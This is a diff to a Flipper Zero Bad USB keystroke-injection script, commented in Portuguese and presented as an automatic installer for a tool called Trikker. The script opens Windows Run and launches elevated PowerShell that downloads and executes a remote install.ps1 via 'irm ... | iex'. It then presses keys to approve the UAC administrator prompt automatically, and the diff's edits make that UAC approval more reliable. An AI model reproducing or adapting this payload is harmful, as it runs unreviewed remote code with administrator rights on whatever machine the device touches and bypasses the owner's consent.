@@ -3,7 +3,7 @@ REM  Trikker - Instalador automatico via Bad USB (Flipper Zero)
 REM
 REM  O que faz (no Windows conectado):
 REM   1) Abre o Executar (Win + R) e inicia o PowerShell
-REM   2) Solicita elevacao (UAC) e o Bad USB confirma "Sim"
+REM   2) Solicita elevacao (UAC: "Sim" / "Nao") e o Bad USB confirma "Sim"
 REM   3) O PowerShell (Administrador) baixa o Trikker_Windows.zip do GitHub:
 REM        https://raw.githubusercontent.com/jjfreygg/trikrr/main/Trikker_Windows.zip
 REM   4) Instala (extrai) em %LOCALAPPDATA%\Trikker
@@ -30,23 +30,24 @@ GUI r
 DELAY 1500
 
 REM Inicia o PowerShell normal, que se reabre como Administrador (UAC)
-REM (o comando tem ~160 caracteres, dentro do limite do Executar)
+REM (o comando tem ~163 caracteres, dentro do limite do Executar)
 STRING powershell -C "Start-Process powershell -Verb RunAs -ArgumentList '-NoProfile -Command irm https://raw.githubusercontent.com/jjfreygg/trikrr/main/install.ps1|iex'"
 DELAY 800
 ENTER
 
-REM Espera a janela do UAC aparecer
-DELAY 4500
+REM Espera a janela do UAC aparecer ("Deseja permitir..." com botoes Sim / Nao)
+DELAY 5000
 
-REM Confirma "Sim" no UAC (Alt + Y)
-ALT y
-DELAY 800
-
-REM Confirmacao extra (caso o UAC tenha demorado ou esteja em outro idioma):
-REM seleciona o botao da esquerda ("Sim") e confirma
+REM Escolhe o botao da esquerda (Sim) e confirma
 LEFT
-DELAY 300
+DELAY 400
 ENTER
 
-REM Espera o PowerShell Administrador abrir, baixar e instalar
-DELAY 6000
+REM Reforco: se o UAC demorou para aparecer, confirma o botao padrao (Sim) de novo
+DELAY 3000
+LEFT
+DELAY 400
+ENTER
+
+REM Espera o PowerShell Administrador abrir, baixar, instalar e abrir o Trikker
+DELAY 8000
